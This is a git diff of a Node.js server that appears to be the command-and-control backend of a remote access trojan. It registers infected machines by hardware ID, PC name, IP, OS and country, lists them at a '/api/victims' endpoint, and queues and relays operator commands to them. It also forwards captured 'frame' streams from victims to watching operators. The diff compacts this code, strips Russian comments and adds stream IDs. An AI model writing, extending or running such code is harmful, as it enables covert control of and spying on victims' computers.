@@ -11,7 +11,7 @@ app.use(express.json({ limit: '50mb' }));
 
 let clients = [];
 let watchers = new Map();
-let pendingCommands = []; // очередь команд для клиентов, которые ещё не подключились по WS
+let pendingCommands = [];
 
 async function lookupCountry(ip) {
     if (!ip || ip === '0.0.0.0' || ip.startsWith('127.') ||
@@ -31,7 +31,6 @@ app.post('/api/register', async (req, res) => {
     const b = req.body || {};
     const hwid = b.hwid || b.uid;
     if (!hwid) return res.status(400).json({ error: 'hwid required' });
-
     let c = clients.find(x => x.hwid === hwid);
     if (c) {
         c.pcName = b.pcName || c.pcName;
@@ -48,16 +47,10 @@ app.post('/api/register', async (req, res) => {
     } else {
         const geo = await lookupCountry(b.publicIp || b.ip);
         clients.push({
-            hwid,
-            pcName: b.pcName || 'Unknown',
-            ip: b.ip || '0.0.0.0',
-            publicIp: b.publicIp || '',
-            os: b.os || 'N/A',
-            country: geo.country,
-            countryCode: geo.code,
-            status: 'online',
-            lastSeen: Date.now(),
-            ws: null
+            hwid, pcName: b.pcName || 'Unknown', ip: b.ip || '0.0.0.0',
+            publicIp: b.publicIp || '', os: b.os || 'N/A',
+            country: geo.country, countryCode: geo.code,
+            status: 'online', lastSeen: Date.now(), ws: null
         });
     }
     res.json({ ok: true });
@@ -65,13 +58,8 @@ app.post('/api/register', async (req, res) => {
 
 app.get('/api/victims', (req, res) => {
     res.json(clients.map(c => ({
-        hwid: c.hwid,
-        pcName: c.pcName,
-        ip: c.ip,
-        publicIp: c.publicIp,
-        os: c.os,
-        country: c.country,
-        countryCode: c.countryCode,
+        hwid: c.hwid, pcName: c.pcName, ip: c.ip, publicIp: c.publicIp,
+        os: c.os, country: c.country, countryCode: c.countryCode,
         status: c.status || 'offline'
     })));
 });
@@ -98,49 +86,37 @@ wss.on('connection', (ws) => {
             const c = clients.find(x => x.hwid === ws.hwid);
             if (c) { c.ws = ws; c.status = 'online'; c.lastSeen = Date.now(); }
             ws.send(JSON.stringify({ type: 'registered', hwid: ws.hwid }));
-
-            // Отправить клиенту накопившиеся команды
             pendingCommands = pendingCommands.filter(pc => {
                 if (pc.hwid === ws.hwid) {
-                    ws.send(JSON.stringify({ type: 'command', id: pc.id, cmd: pc.cmd, payload: pc.payload }));
+                    ws.send(JSON.stringify({ type: 'command', id: pc.id, cmd: pc.cmd, payload: pc.payload, streamId: pc.streamId }));
                     return false;
                 }
                 return true;
             });
             return;
         }
-
         if (msg.type === 'ping') {
             const c = clients.find(x => x.hwid === msg.hwid);
             if (c) { c.lastSeen = Date.now(); c.status = 'online'; }
             return;
         }
-
         if (msg.type === 'watch') {
-            ws.role = 'viewer';
-            ws.hwid = msg.hwid;
+            ws.role = 'viewer'; ws.hwid = msg.hwid;
             if (!watchers.has(msg.hwid)) watchers.set(msg.hwid, new Set());
             watchers.get(msg.hwid).add(ws);
             return;
         }
-
         if (msg.type === 'unwatch') {
             if (ws.hwid && watchers.has(ws.hwid)) watchers.get(ws.hwid).delete(ws);
-            ws.hwid = null;
-            return;
+            ws.hwid = null; return;
         }
-
         if (ws.role === 'viewer' && msg.type === 'command') {
             const c = clients.find(x => x.hwid === msg.hwid);
-            const cmdObj = { type: 'command', id: msg.id, cmd: msg.cmd, payload: msg.payload };
-            if (c && c.ws && c.ws.readyState === 1) {
-                c.ws.send(JSON.stringify(cmdObj));
-            } else {
-                pendingCommands.push({ hwid: msg.hwid, id: msg.id, cmd: msg.cmd, payload: msg.payload });
-            }
+            const cmdObj = { type: 'command', id: msg.id, cmd: msg.cmd, payload: msg.payload, streamId: msg.streamId };
+            if (c && c.ws && c.ws.readyState === 1) c.ws.send(JSON.stringify(cmdObj));
+            else pendingCommands.push({ hwid: msg.hwid, id: msg.id, cmd: msg.cmd, payload: msg.payload, streamId: msg.streamId });
             return;
         }
-
         if (ws.role === 'client' && msg.type === 'result') {
             const set = watchers.get(ws.hwid);
             if (set) {
@@ -149,11 +125,10 @@ wss.on('connection', (ws) => {
             }
             return;
         }
-
         if (ws.role === 'client' && msg.type === 'frame') {
             const set = watchers.get(ws.hwid);
             if (set) {
-                const out = JSON.stringify({ type: 'frame', stream: msg.stream, data: msg.data });
+                const out = JSON.stringify({ type: 'frame', stream: msg.stream, streamId: msg.streamId, data: msg.data });
                 set.forEach(v => { if (v.readyState === 1) v.send(out); });
             }
             return;
